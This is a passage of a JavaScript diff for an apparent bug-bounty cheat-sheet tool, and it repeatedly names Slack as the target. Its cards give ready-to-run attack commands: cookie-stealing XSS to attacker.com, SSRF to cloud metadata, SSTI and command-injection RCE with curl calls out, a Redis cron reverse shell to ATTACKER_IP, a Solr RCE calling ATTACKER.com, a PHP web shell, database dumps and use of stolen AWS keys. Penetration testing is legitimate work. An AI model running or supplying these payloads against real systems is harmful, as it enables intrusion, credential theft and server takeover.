+      cmd:`# Basic\n<script>alert(1)<\/script>\n<img src=x onerror=alert(1)>\n<svg onload=alert(1)>\n\n# HTML attribute context\n" onmouseover="alert(1)\n' autofocus onfocus='alert(1)\n\n# JavaScript context\n';alert(1)//\n<\/script><script>alert(1)<\/script>\n\n# WAF bypass\n<scRiPt>alert(1)<\/scRiPt>\n<img src=x oNeRrOr=alert(1)>\n<svg/onload=alert&#40;1&#41;>\n<iframe src="javascript:alert(1)">\n\n# Fetch cookie (exfiltrate)\n<script>fetch('https://attacker.com/x?c='+document.cookie)<\/script>`,
+      explain:`<strong>Context matters:</strong> If reflected inside <span class="highlight">href=""</span>, use <span class="highlight">javascript:alert(1)</span>. Inside a <span class="highlight">&lt;script&gt;</span> tag, close it first. <strong>WAF bypasses:</strong> case variation, HTML entities, null bytes, alternate encodings. <strong>Impact escalation:</strong> Don't just alert(1) — exfiltrate cookies with <span class="highlight">fetch()</span> or steal localStorage tokens for account takeover proof. This is what gets critical ratings.`, saveAs:'xss_payloads' }),
+  ]) +
+  group('SSRF — Server-Side Request Forgery', 'exploit', [
+    makeCard({ tool:'SSRF Detection & Bypass', desc:'Test URL parameters for SSRF — access cloud metadata, internal services', severity:'critical', type:'exploit',
+      cmd:`# Payloads to try in URL parameters (webhook_url, url, redirect, src, etc)\n# AWS Metadata (instant critical on AWS)\nhttp://169.254.169.254/latest/meta-data/\nhttp://169.254.169.254/latest/meta-data/iam/security-credentials/\n\n# GCP Metadata\nhttp://metadata.google.internal/computeMetadata/v1/\nhttp://169.254.169.254/computeMetadata/v1/instance/service-accounts/\n\n# Azure Metadata\nhttp://169.254.169.254/metadata/instance\n\n# Bypass filters\nhttp://[::ffff:169.254.169.254]/latest/meta-data/\nhttp://0177.0.0.254/latest/meta-data/  # Octal\nhttp://2130706433/latest/meta-data/     # Decimal IP\nhttp://169.254.169.254.nip.io/latest/meta-data/\n\n# Slack-specific: Event subscriptions URL field\n# POST to api.slack.com/apps/APP_ID/event-subscriptions\n# with url=http://169.254.169.254/latest/meta-data/`,
+      explain:`SSRF lets you make the <strong>server</strong> fetch a URL. AWS metadata at <span class="highlight">169.254.169.254</span> returns IAM credentials — <strong>full AWS account takeover</strong>. Bypass techniques: <span class="highlight">[::ffff:]</span> IPv6 representation, <span class="highlight">nip.io</span> DNS service that resolves any IP, octal/decimal IP notation. <strong>Critical in bug bounties</strong> — cloud metadata SSRF = instant critical finding. Look in: image URLs, webhook endpoints, PDF generators, import functions.`, saveAs:'ssrf_payloads' }),
+    makeCard({ tool:'ssrfmap + interactsh', desc:'Automated SSRF discovery with out-of-band callbacks', severity:'critical', type:'exploit',
+      cmd:`# Setup interactsh for OOB detection\ninteractsh-client -v\n# Note your callback URL e.g. https://xyz.oast.me\n\n# ssrfmap\npython3 ssrfmap.py -r request.txt -p url --lhost xyz.oast.me\n\n# Burp Collaborator alternative\n# Use https://app.interactsh.com for free OAST server`,
+      explain:`<span class="highlight">interactsh</span> is the open-source Burp Collaborator alternative. Creates callback URL that records DNS/HTTP/SMTP hits. <strong>Critical for blind SSRF</strong> — even if you can't see the response, DNS resolution proves SSRF. <span class="highlight">-r request.txt</span> uses Burp request file. <span class="highlight">-p url</span> parameter to inject. <strong>Install:</strong> go install github.com/projectdiscovery/interactsh/cmd/interactsh-client@latest`, saveAs:'ssrf_oob' }),
+  ]) +
+  group('SSTI / LFI / XXE / RCE', 'exploit', [
+    makeCard({ tool:'SSTI — Server-Side Template Injection', desc:'Detect SSTI in Jinja2, Twig, Smarty, Pebble, Mako templates', severity:'critical', type:'exploit',
+      cmd:`# Detection payloads (in any user-controlled field)\n{{7*7}}           # → 49 = Jinja2/Twig\n\${7*7}            # → 49 = FreeMarker\n#{7*7}            # → 49 = Pebble/Mako\n<%= 7*7 %>        # → 49 = ERB (Ruby)\n{{7*'7'}}         # → 7777777 = Twig\n\n# Jinja2 RCE\n{{config.__class__.__init__.__globals__['os'].popen('id').read()}}\n{{''.__class__.__mro__[1].__subclasses__()[407]('id',shell=True,stdout=-1).communicate()}}\n\n# Twig RCE\n{{_self.env.registerUndefinedFilterCallback(\"system\")}}\n{{_self.env.getFilter(\"id\")}}`,
+      explain:`SSTI occurs when user input is embedded directly into a template engine. <strong>Highest impact</strong> — typically leads to RCE. Detection: inject <span class="highlight">{{7*7}}</span> — if response shows <span class="highlight">49</span> you have SSTI. Each engine has different syntax; the arithmetic test identifies which engine. Look in: email subjects, profile names, error messages, PDF generators. <strong>Install tplmap:</strong> git clone https://github.com/epinna/tplmap`, saveAs:'ssti_payloads' }),
+    makeCard({ tool:'LFI — Local File Inclusion', desc:'Read arbitrary files from the server via path traversal', severity:'high', type:'exploit',
+      cmd:`# Basic LFI payloads\n/etc/passwd\n../../../etc/passwd\n....//....//....//etc/passwd\n%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd  # URL encoded\n..%252f..%252f..%252fetc%252fpasswd       # Double encoded\n\n# PHP filters (read PHP source code)\nphp://filter/convert.base64-encode/resource=index.php\n\n# Log poisoning → RCE\n# 1. Poison /var/log/apache2/access.log via User-Agent\n# 2. Then include: ../var/log/apache2/access.log\n\n# Files to target\n/etc/passwd\n/etc/shadow\n/proc/self/environ\n/.aws/credentials\n/home/${d}/.ssh/id_rsa\n/var/www/html/config.php`,
+      explain:`<span class="highlight">php://filter</span> reads PHP file source in base64 — reveals database passwords in config files. <strong>Log poisoning:</strong> set malicious User-Agent like <span class="highlight">&lt;?php system($_GET['cmd']); ?&gt;</span>, then include the log file to execute PHP. <strong>Files to target:</strong> /etc/passwd (user enumeration), /proc/self/environ (env vars = secrets), ~/.aws/credentials. Use fuzzing tool with LFI wordlist from SecLists.`, saveAs:'lfi_payloads' }),
+    makeCard({ tool:'XXE — XML External Entity', desc:'Read files/SSRF via malicious XML in file uploads or SOAP APIs', severity:'high', type:'exploit',
+      cmd:`# Basic XXE payload (in any XML input)\n<?xml version="1.0" encoding="ISO-8859-1"?>\n<!DOCTYPE foo [\n  <!ELEMENT foo ANY>\n  <!ENTITY xxe SYSTEM "file:///etc/passwd">\n]>\n<foo>&xxe;</foo>\n\n# Blind XXE via OOB\n<!DOCTYPE foo [\n  <!ENTITY % xxe SYSTEM "http://your-server.com/xxe.dtd">\n  %xxe;\n]>\n\n# SSRF via XXE\n<!DOCTYPE foo [ <!ENTITY ssrf SYSTEM "http://169.254.169.254/latest/meta-data/"> ]>\n<foo>&ssrf;</foo>`,
+      explain:`XXE vulnerabilities exist in any XML parser that processes user-supplied XML. Look for: file upload accepting .docx/.xlsx/.svg/.xml, SOAP APIs, REST APIs that accept XML content-type, SVG processing. <strong>Impact:</strong> file read, SSRF, DoS (billion laughs attack). <span class="highlight">Blind XXE</span> uses OOB technique — DTD on your server exfiltrates data via DNS/HTTP. Always try changing <span class="highlight">Content-Type: application/json</span> to <span class="highlight">application/xml</span>.`, saveAs:'xxe_payloads' }),
+    makeCard({ tool:'Command Injection', desc:'Inject OS commands via shell metacharacters', severity:'critical', type:'exploit',
+      cmd:`# Detection payloads\n; id\n| id\n& id\n&& id\n|| id\n\`id\`\n$(id)\n\n# Blind detection (time-based)\n; sleep 10 #\n| timeout 10\n& ping -c 10 127.0.0.1\n\n# OOB (out-of-band)\n; curl http://your-server.com/$(whoami)\n| wget http://your-server.com/$(id|base64)\n\n# Bypass filters\n;i\\d\n\${IFS}id\n'i'd`,
+      explain:`Command injection in URL parameters, form fields, ping utilities, DNS lookup features, image conversion tools (ImageMagick), PDF generators. <strong>Time-based detection</strong> is key for blind injections — <span class="highlight">sleep 10</span> causing 10-second delay confirms injection. <span class="highlight">\${IFS}</span> is the Internal Field Separator (space alternative). OOB confirms blind RCE. <strong>Highest impact vulnerability class in bug bounty — often critical.</strong>`, saveAs:'cmd_injection' }),
+  ]);
+}
+
+// ─── PHASE 6: AUTH / API ─────────────────────────────────
+function renderAuthApi() {
+  const d = D();
+  return intro(`<strong>Authentication, Authorization & API Testing</strong> — JWT attacks, OAuth flows, IDOR, CORS, and GraphQL testing against <strong>${escapeHtml(d)}</strong>. Authentication flaws are the highest-paid bug class.`) +
+  group('JWT — JSON Web Token Attacks', 'exploit', [
+    makeCard({ tool:'jwt_tool', desc:'Audit JWT tokens — alg:none, RS256→HS256, weak secrets', severity:'critical', type:'exploit',
+      cmd:`python3 jwt_tool.py YOUR.JWT.TOKEN -T  # Tamper mode\npython3 jwt_tool.py YOUR.JWT.TOKEN -X a  # alg:none attack\npython3 jwt_tool.py YOUR.JWT.TOKEN -C -d /usr/share/wordlists/rockyou.txt  # Crack secret\npython3 jwt_tool.py YOUR.JWT.TOKEN -pk server.pub -X s  # RS256 → HS256 confusion\npython3 jwt_tool.py -t https://${d}/api/user -rh "Authorization: Bearer TOKEN" -M at`,
+      explain:`<strong>alg:none attack:</strong> Change algorithm to "none" and remove signature — some servers accept it. <strong>RS256→HS256:</strong> Get server's RSA public key, use it as HMAC secret for HS256 — server verifies successfully. <strong>Crack secret:</strong> Weak secrets like "secret", "password" are common. <span class="highlight">-M at</span> tests all attacks automatically. <strong>Install:</strong> git clone https://github.com/ticarpi/jwt_tool && pip3 install -r requirements.txt`, saveAs:'jwt_tool' }),
+  ]) +
+  group('OAuth 2.0 Testing', 'exploit', [
+    makeCard({ tool:'OAuth Misconfigs', desc:'Test redirect_uri validation, state parameter, token leakage', severity:'critical', type:'exploit',
+      cmd:`# Test redirect_uri bypass\nhttps://${d}/oauth/authorize?client_id=CLIENT&redirect_uri=https://evil.com&scope=read\nhttps://${d}/oauth/authorize?client_id=CLIENT&redirect_uri=https://${d}.evil.com&scope=read\nhttps://${d}/oauth/authorize?client_id=CLIENT&redirect_uri=https://${d}/callback/../evil&scope=read\n\n# Missing state parameter (CSRF)\nhttps://${d}/oauth/authorize?client_id=CLIENT&redirect_uri=LEGIT&scope=read\n# No state = CSRF → account takeover\n\n# Token in Referer\n# 1. Authenticate and get code\n# 2. Check if code leaks in Referer header to analytics`,
+      explain:`<strong>redirect_uri bypass:</strong> Add extra characters after legit domain. <strong>State parameter missing = CSRF:</strong> Attacker crafts authorization URL, victim clicks → attacker's account linked to victim's. <strong>Referrer leak:</strong> Authorization code in URL → leaked to third-party analytics via Referer header → account takeover. OAuth bugs are regularly worth $5,000–$20,000 in bug bounties.`, saveAs:'oauth_testing' }),
+  ]) +
+  group('IDOR — Insecure Direct Object Reference', 'exploit', [
+    makeCard({ tool:'IDOR Testing', desc:'Access other users data by changing object identifiers', severity:'high', type:'exploit',
+      cmd:`# Burp Intruder — numeric ID enumeration\nGET /api/users/§1001§/profile  → try 1000-1100\nGET /api/orders/§ORDER_ID§      → change your order ID\n\n# UUID-based IDOR (harder but common)\n# Collect UUIDs from other endpoints, try them here\n\n# IDOR in file download\nGET /files/download?id=12345 → change to 12344, 12346\n\n# IDOR in API\ncurl -H "Authorization: Bearer TOKEN_A" https://${d}/api/user/USER_B_ID\ncurl -H "Authorization: Bearer TOKEN_A" https://${d}/api/user/USER_B_ID/documents\n\n# Parameter pollution\nGET /api/transfer?from=ATTACKER_ACCT&to=TARGET&from=TARGET_ACCT`,
+      explain:`<strong>Most common high-severity bug in bug bounty.</strong> Create two accounts (A and B). Authenticate as A. Access B's resources. Check: user profiles, orders, files, messages, invoices, any resource with an ID. <strong>Horizontal IDOR:</strong> same role, access other user's data. <strong>Vertical IDOR:</strong> access admin resources as regular user. <strong>UUID IDOR:</strong> collect UUIDs from API responses, use them across endpoints. Always check <span class="highlight">id</span>, <span class="highlight">user_id</span>, <span class="highlight">account</span>, <span class="highlight">invoice_id</span> params.`, saveAs:'idor_testing' }),
+  ]) +
+  group('CORS Misconfiguration', 'exploit', [
+    makeCard({ tool:'cors-scanner + manual', desc:'Detect CORS misconfigs that allow cross-origin credential theft', severity:'high', type:'exploit',
+      cmd:`# Test CORS manually\ncurl -H "Origin: https://evil.com" -I https://${d}/api/user\n# Look for: Access-Control-Allow-Origin: https://evil.com\n# And: Access-Control-Allow-Credentials: true\n\n# Test null origin\ncurl -H "Origin: null" -I https://${d}/api/user\n\n# Test subdomain\ncurl -H "Origin: https://evil.${d}" -I https://${d}/api/user\n\n# Automated\npython3 corsy.py -u https://${d} --headers "Cookie: session=TOKEN"\ncors-scanner https://${d} -H "Cookie: session=TOKEN"`,
+      explain:`<strong>The dangerous combination:</strong> <span class="highlight">Access-Control-Allow-Origin: https://evil.com</span> + <span class="highlight">Access-Control-Allow-Credentials: true</span>. This lets evil.com make credentialed requests. Exploit: create a page on attacker domain that fetches <span class="highlight">/api/user</span> with the victim's cookies → reads sensitive data. <strong>Null origin test:</strong> Some servers trust null origin (sandboxed iframes can be null). <strong>Install corsy:</strong> git clone https://github.com/s0md3v/Corsy`, saveAs:'cors_scan' }),
+  ]) +
+  group('GraphQL Testing', 'web', [
+    makeCard({ tool:'GraphQL Introspection + Attacks', desc:'Enumerate GraphQL schema, find hidden queries, IDOR, injection', severity:'high', type:'web',
+      cmd:`# Test if GraphQL endpoint exists\ncurl -s -X POST https://${d}/graphql -H "Content-Type: application/json" \\\n  -d '{"query":"{__schema{types{name}}}"}\n\n# Full schema introspection\ncurl -s -X POST https://${d}/graphql -H "Content-Type: application/json" \\\n  -d '{"query":"{__schema{queryType{name}mutationType{name}types{kind name fields{name args{name}}}}}"}'\n\n# Try to access admin queries (IDOR)\ncurl -X POST https://${d}/graphql -H "Content-Type: application/json" \\\n  -d '{"query":"{users{id email password role}}"}'\n\n# SQLi in GraphQL argument\ncurl -X POST https://${d}/graphql -H "Content-Type: application/json" \\\n  -d '{"query":"{user(id: \"1 OR 1=1\"){ email }}"}'`,
+      explain:`<strong>Introspection enabled in production = schema exposure.</strong> The __schema query dumps ALL types, queries, mutations, and their arguments. Look for: hidden admin queries, <span class="highlight">deleteUser</span>, <span class="highlight">getAllUsers</span>, <span class="highlight">updateRole</span>. Test injection in query arguments. <strong>Batching attacks:</strong> GraphQL often allows sending arrays of queries → brute force rate limit bypass. <strong>Tool:</strong> Use InQL (Burp extension) or graphw00f for comprehensive testing.`, saveAs:'graphql_testing' }),
+  ]);
+}
+
+// ─── PHASE 7: DATABASE ───────────────────────────────────
+function renderDatabase() {
+  const d = D();
+  return intro(`<strong>Database & Storage Attacks</strong> — Testing exposed or accessible database services on <strong>${escapeHtml(d)}</strong>. Misconfigured databases (Redis, MongoDB, Elasticsearch without auth) are critical findings.`) +
+  group('MySQL / MariaDB', 'db', [
+    makeCard({ tool:'MySQL External Access', desc:'Connect to exposed MySQL and enumerate databases', severity:'critical', type:'db',
+      cmd:`mysql -h ${d} -u root -p  # Try empty password, root, admin\nmysql -h ${d} -u root\nnmap --script mysql-info,mysql-databases,mysql-empty-password,mysql-users -p 3306 ${d}\n\n# Check for empty root password\nmysqladmin -h ${d} -u root status\n\n# List databases\nSHOW DATABASES;\nSELECT schema_name FROM information_schema.schemata;\n\n# Dump all\nmysqldump -h ${d} -u root -p --all-databases > dump_${d}.sql`,
+      explain:`MySQL exposed on port 3306 with empty root password is a critical finding. <span class="highlight">mysql-empty-password</span> NSE script auto-detects. After access: <span class="highlight">SHOW DATABASES</span> → <span class="highlight">USE targetdb</span> → <span class="highlight">SHOW TABLES</span> → <span class="highlight">SELECT * FROM users</span>. <strong>Common empty password credentials:</strong> root:, root:root, root:password, admin:admin. <strong>SQLmap</strong> can also dump data via injection.`, saveAs:'mysql_attack' }),
+  ]) +
+  group('Redis — In-Memory Database', 'db', [
+    makeCard({ tool:'Redis Unauthenticated Access', desc:'Connect to Redis — often no auth, allows file write = RCE', severity:'critical', type:'db',
+      cmd:`redis-cli -h ${d} ping  # Should return PONG\nredis-cli -h ${d} info\nredis-cli -h ${d} keys '*'\nredis-cli -h ${d} get KEYNAME\n\n# Data dump\nredis-cli -h ${d} --no-auth-warning -a "" dump\n\n# RCE via cron job (if Redis running as root)\nredis-cli -h ${d} config set dir /var/spool/cron\nredis-cli -h ${d} config set dbfilename root\nredis-cli -h ${d} set EVIL "\\n\\n*/1 * * * * bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1\\n\\n"\nredis-cli -h ${d} save\n\n# SSH key injection\nredis-cli -h ${d} config set dir /root/.ssh\nredis-cli -h ${d} config set dbfilename authorized_keys\nredis-cli -h ${d} set KEY "$(cat ~/.ssh/id_rsa.pub)"`,
+      explain:`Redis on port 6379 often has NO authentication. <span class="highlight">redis-cli ping → PONG</span> confirms unauthenticated access. <strong>RCE via cron:</strong> If Redis runs as root, write a reverse shell cron job. <strong>SSH key injection:</strong> Write your public key to /root/.ssh/authorized_keys → passwordless SSH. Slack uses Redis; check if any internal Redis ports are accidentally exposed. <strong>CRITICAL severity — instant full server compromise.</strong>`, saveAs:'redis_attack' }),
+  ]) +
+  group('MongoDB', 'db', [
+    makeCard({ tool:'MongoDB Unauthenticated Access', desc:'Access MongoDB without credentials — dump all collections', severity:'critical', type:'db',
+      cmd:`mongo ${d}:27017  # No auth\nmongo --host ${d} --port 27017\n\n# Check with mongosh\nmongosh "mongodb://${d}:27017"\n\n# Commands after access\nshow dbs\nuse admin\ndb.system.users.find()\nuse <database>\nshow collections\ndb.<collection>.find().limit(100)\n\n# Automated\nnmap --script mongodb-info,mongodb-databases -p 27017 ${d}\nnosqlmap -u "https://${d}/api/users?id=1"`,
+      explain:`MongoDB default install has no authentication. Common in development environments accidentally exposed to internet. After connecting: <span class="highlight">show dbs</span> lists all databases. <span class="highlight">db.users.find()</span> dumps user collection (emails + password hashes). <strong>NoSQLMap:</strong> automated NoSQL injection and exploitation tool — like SQLMap for MongoDB. Attack: <span class="highlight">{"username": {"$gt": ""}, "password": {"$gt": ""}}</span> bypasses auth. <strong>Install:</strong> apt install mongodb-clients`, saveAs:'mongodb_attack' }),
+  ]) +
+  group('Elasticsearch / Solr', 'db', [
+    makeCard({ tool:'Elasticsearch Unauthenticated', desc:'Dump Elasticsearch indices — often contains PII, logs, secrets', severity:'critical', type:'db',
+      cmd:`# Check if exposed\ncurl -s https://${d}:9200/ | jq .\ncurl -s http://${d}:9200/_cat/indices?v\ncurl -s http://${d}:9200/_cat/nodes?v\n\n# Dump index\ncurl -s http://${d}:9200/INDEX_NAME/_search?size=100\ncurl -s http://${d}:9200/_all/_search?q=password\ncurl -s http://${d}:9200/_all/_search?q=email\n\n# Check all indices\ncurl -s http://${d}:9200/_cat/indices?h=index | while read idx; do\n  echo "=== $idx ==="\n  curl -s "http://${d}:9200/\${idx}/_search?size=1"\ndone`,
+      explain:`Elasticsearch on port 9200 is frequently left open without authentication. <span class="highlight">_cat/indices</span> lists all data indices. One HTTP GET request can dump millions of records. <strong>Historical leaks:</strong> Elasticsearch has been the source of many major data breaches (500M+ records exposed). Look for indices named: users, logs, emails, customers, credentials, passwords, tokens. Slack uses Elasticsearch for internal log search — if any external instance is found, report immediately as critical.`, saveAs:'elasticsearch_attack' }),
+    makeCard({ tool:'SolrCloud Attack', desc:'Exploit Apache Solr — RCE via DataImportHandler', severity:'critical', type:'db',
+      cmd:`# Solr admin UI check\ncurl http://${d}:8983/solr/admin/info/system\ncurl http://${d}:8983/solr/admin/cores\n\n# DataImportHandler RCE (CVE-2019-0193)\ncurl "http://${d}:8983/solr/CORE/dataimport?command=full-import&debug=true&verbose=true" \\\n  -H "Content-Type: application/json" \\\n  -d '{"dataConfig":"<dataConfig><dataSource type=\\"URLDataSource\\"/><document><entity name=\\"x\\" url=\\"http://ATTACKER.com/rce\\"/></document></dataConfig>"}'\n\n# XXE via update (CVE-2017-12629)\nnmap --script http-solr-log4shell -p 8983 ${d}`,
+      explain:`Solr is used by Slack for message search (confirmed from CTO description). Solr admin UI on 8983 should NOT be externally accessible. <strong>DataImportHandler RCE:</strong> Allows arbitrary URL fetching with XXE and RCE capabilities. <strong>Log4Shell (CVE-2021-44228):</strong> Solr was vulnerable. Always check for Solr admin UI exposure. If accessible externally, it's a critical finding regardless of RCE capability.`, saveAs:'solr_attack' }),
+  ])+
+  group('PostgreSQL / MSSQL', 'db', [
+    makeCard({ tool:'PostgreSQL Testing', desc:'Connect to Postgres — default credentials, RCE via COPY TO', severity:'high', type:'db',
+      cmd:`psql -h ${d} -U postgres -W  # Default user: postgres\npg_isready -h ${d} -p 5432\n\n# After connection\n\\list\n\\connect <database>\n\\dt\nSELECT version();\nSELECT current_user;\nSELECT * FROM information_schema.tables;\n\n# RCE via COPY (if superuser)\nCREATE TABLE pwn(data text);\nCOPY pwn FROM PROGRAM 'id; whoami; cat /etc/passwd';`,
+      explain:`PostgreSQL default user is <span class="highlight">postgres</span> with no password or password <span class="highlight">postgres</span>. <span class="highlight">COPY FROM PROGRAM</span> executes OS commands if the user is a superuser — instant RCE. <span class="highlight">pg_isready</span> checks if port is accepting connections. Also check for <span class="highlight">LOAD</span> extension attacks (load malicious .so file). SQLMap supports PostgreSQL injection with <span class="highlight">--dbms=postgresql</span>.`, saveAs:'postgresql_attack' }),
+  ]);
+}
+
+// ─── PHASE 8: CLOUD / AWS ────────────────────────────────
+function renderCloud() {
+  const d = D();
+  return intro(`<strong>Cloud Infrastructure Testing</strong> — AWS, GCP, Azure metadata endpoints, S3 bucket enumeration, and cloud misconfiguration detection for <strong>${escapeHtml(d)}</strong>. Slack runs on AWS — cloud findings are high-impact.`) +
+  group('AWS S3 Bucket Attacks', 'cloud', [
+    makeCard({ tool:'S3 Bucket Enumeration', desc:'Find and access misconfigured S3 buckets — public read/write', severity:'critical', type:'cloud',
+      cmd:`# Find buckets by name\naws s3 ls s3://${d} --no-sign-request\naws s3 ls s3://${d.split('.')[0]}-assets --no-sign-request\naws s3 ls s3://${d.split('.')[0]}-backup --no-sign-request\naws s3 ls s3://${d.split('.')[0]}-dev --no-sign-request\n\n# Enumerate with tools\npython3 s3scanner.py --bucket-file buckets_${d}.txt\nbucket_finder.rb ${d}\n\n# Download all files (if public read)\naws s3 sync s3://BUCKET_NAME /tmp/bucket_dump --no-sign-request\n\n# Check write access\naws s3 cp /tmp/test.txt s3://BUCKET_NAME/test.txt --no-sign-request`,
+      explain:`Public S3 buckets are a critical finding. Common bucket names: <span class="highlight">company-assets</span>, <span class="highlight">company-backup</span>, <span class="highlight">company-dev</span>, <span class="highlight">company-data</span>, <span class="highlight">company-logs</span>. <strong>Write access = defacement, malware distribution.</strong> Download and grep for: passwords, API keys, private keys, PII. <span class="highlight">--no-sign-request</span> tests without AWS credentials. <strong>Install:</strong> pip install awscli`, saveAs:'s3_enum' }),
+  ]) +
+  group('AWS Metadata Service', 'cloud', [
+    makeCard({ tool:'IMDS — Instance Metadata Service', desc:'Access EC2 metadata to steal IAM credentials (via SSRF)', severity:'critical', type:'cloud',
+      cmd:`# Directly (if on EC2 instance or via SSRF)\ncurl http://169.254.169.254/latest/meta-data/\ncurl http://169.254.169.254/latest/meta-data/iam/security-credentials/\ncurl http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE_NAME\n\n# IMDSv2 (token required)\nTOKEN=$(curl -s -X PUT "http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 21600")\ncurl -H "X-aws-ec2-metadata-token: $TOKEN" http://169.254.169.254/latest/meta-data/iam/security-credentials/\n\n# After getting credentials — use them\nexport AWS_ACCESS_KEY_ID=ASIA...\nexport AWS_SECRET_ACCESS_KEY=...\nexport AWS_SESSION_TOKEN=...\naws sts get-caller-identity\naws s3 ls\naws ec2 describe-instances`,
+      explain:`<strong>SSRF → AWS Metadata = Critical.</strong> Any SSRF on AWS-hosted application can access <span class="highlight">169.254.169.254</span>. The IAM credentials endpoint returns temporary AWS keys. With those keys: list S3 buckets, describe EC2 instances, access Secrets Manager, escalate privileges. <strong>IMDSv2</strong> requires a PUT request first for a token — some SSRF bypasses work against IMDSv2 too. This is a regular $10,000–$50,000 finding.`, saveAs:'aws_metadata' }),
+    makeCard({ tool:'AWS Credential & Secret Scanning', desc:'Find leaked AWS keys in code, environment, and config files', severity:'critical', type:'cloud',
+      cmd:`# Scan for AWS keys in git repos\ngitleaks detect --source=. --report-format json --report-path leaks_${d}.json\ntrufflehog git file://. --json\n\n# Common locations to check\ncurl https://${d}/.env\ncurl https://${d}/.aws/credentials\ncurl https://${d}/config.php\ncurl https://${d}/config.js\ncurl https://${d}/app/config/parameters.yml\ncurl https://${d}/wp-config.php  # WordPress\n\n# Verify if key is valid\naws sts get-caller-identity --profile leaked`,
+      explain:`Look for AWS keys starting with <span class="highlight">AKIA</span> (permanent) or <span class="highlight">ASIA</span> (temporary). GitHub dorks: <span class="highlight">site:github.com "AKIA" "${escapeHtml(d)}"</span>. Check: <span class="highlight">.env</span> files, <span class="highlight">config.php</span>, JavaScript files, docker-compose.yml. <strong>Always verify credentials responsibly</strong> — use sts:GetCallerIdentity (read-only, leaves a CloudTrail log). Report immediately and never escalate privileges beyond what's needed to prove impact.`, saveAs:'aws_key_scan' }),
+  ]) +
+  group('Kubernetes & Container Security', 'cloud', [
+    makeCard({ tool:'Kubernetes API Exposure', desc:'Find exposed K8s API servers and etcd — often misconfigured', severity:'critical', type:'cloud',
+      cmd:`# Check if K8s API is exposed\ncurl -k https://${d}:6443/api/v1/namespaces\ncurl -k https://${d}:8443/api/v1/namespaces\ncurl -k https://${d}:443/api/v1/nodes\n\n# Test anonymous access\nkubectl --server=https://${d}:6443 --insecure-skip-tls-verify get pods --all-namespaces\n\n# Etcd (K8s data store — contains secrets)\ncurl http://${d}:2379/v2/keys/?recursive=true\netcdctl --endpoints=http://${d}:2379 get / --prefix --keys-only\n\n# K8s dashboard\ncurl http://${d}:30000/api/v1/namespaces\nnmap -sV -p 6443,8443,2379,2380,10250,10255 ${d}`,
+      explain:`Kubernetes API server on 6443 without RBAC = full cluster access. <strong>Etcd on 2379 unauthenticated = ALL K8s secrets exposed</strong> (service account tokens, API keys, DB passwords). <span class="highlight">kubelet on 10250</span> (read-only on 10255) — unauthenticated kubelet allows: reading pod logs, exec into containers, access to secrets. K8s misconfigurations have caused multiple billion-dollar cloud breaches. <strong>Slack uses Kubernetes</strong> — internal K8s API should never be externally reachable.`, saveAs:'kubernetes_attack' }),
+  ]);
+}
+
+// ─── PHASE 9: FRAMEWORKS ─────────────────────────────────
+function renderFrameworks() {
+  const d = D();
+  return intro(`<strong>Framework & Technology-Specific Testing</strong> — Targeted attacks based on detected technology stack. Different frameworks have different default vulnerabilities and misconfigurations.`) +
+  group('PHP / HHVM / Hack (Slack\'s Core Stack)', 'web', [
+    makeCard({ tool:'PHP Deserialization', desc:'Exploit PHP object deserialization for RCE', severity:'critical', type:'web',
+      cmd:`# Test for deserialization in cookies/params\n# Look for: base64-encoded PHP serialized objects\n# O:4:"User":2:{s:4:"name";s:5:"admin";s:8:"password";s:8:"12345678";}\n\n# Generate gadget chains with phpggc\nphpggc -l  # list all gadget chains\nphpggc Monolog/RCE1 system 'id' | base64\nphpggc Laravel/RCE1 system 'id' | base64\nphpggc WordPress/RCE1 system 'id'\n\n# If PHAR deserialization\n# Upload PHAR file disguised as image, trigger via file:// wrapper`,
+      explain:`PHP serialized objects look like: <span class="highlight">O:8:"stdClass":1:{s:4:"name";s:5:"admin";}</span>. If found in cookies or POST data, test deserialization exploits. <span class="highlight">phpggc</span> generates ready-to-use payload chains for Laravel, Symfony, WordPress, Magento, etc. <strong>PHAR deserialization:</strong> upload a PHAR file (with PHP payload), trigger deserialization via <span class="highlight">phar://</span> stream wrapper. Install phpggc: <span class="highlight">git clone https://github.com/ambionics/phpggc</span>`, saveAs:'php_deserial' }),
+    makeCard({ tool:'PHP File Upload & LFI Chains', desc:'Bypass file upload restrictions, chain LFI to RCE', severity:'high', type:'web',
+      cmd:`# File upload bypass\n# Change MIME type: Content-Type: image/jpeg (for PHP file)\n# Double extension: shell.php.jpg\n# Null byte: shell.php%00.jpg (old PHP)\n# PHP variants: .php3, .php4, .php5, .phtml, .phar\n\n# Test with curl\ncurl -F "file=@shell.php;type=image/jpeg" https://${d}/upload\ncurl -F "file=@shell.php5" https://${d}/api/upload\n\n# After upload: access the file\ncurl https://${d}/uploads/shell.php?cmd=id\n\n# LFI + upload chain\n# 1. Upload PHP shell as image\n# 2. Note upload path from response\n# 3. Include via LFI: ?page=../uploads/shell.jpg`,
+      explain:`<strong>File upload bypass techniques:</strong> Content-Type spoofing (server trusts it), double extension (.php.jpg if server takes first ext), PHP variants (.phtml, .php5 often not blacklisted), null byte injection (older PHP). <strong>LFI chain:</strong> if you have LFI AND file upload, combine them for RCE — upload PHP code as "image", include it via LFI. Check <span class="highlight">.htaccess</span> upload to change handler. <strong>Impact: critical — RCE.</strong>`, saveAs:'php_upload' }),
+  ]) +
+  group('Node.js / Express', 'web', [
+    makeCard({ tool:'Node.js Prototype Pollution', desc:'Pollute Object.prototype for privilege escalation or RCE', severity:'high', type:'web',
+      cmd:`# Test for prototype pollution in JSON POST\ncurl -X POST https://${d}/api/user \\\n  -H "Content-Type: application/json" \\\n  -d '{"__proto__":{"isAdmin":true}}'\n\ncurl -X POST https://${d}/api/user \\\n  -H "Content-Type: application/json" \\\n  -d '{"constructor":{"prototype":{"isAdmin":true}}}'\n\n# Test via query parameters\nhttps://${d}/api?__proto__[isAdmin]=true\nhttps://${d}/api?constructor[prototype][isAdmin]=true\n\n# Check if pollution worked\nGET /api/profile  # Should now have isAdmin: true`,
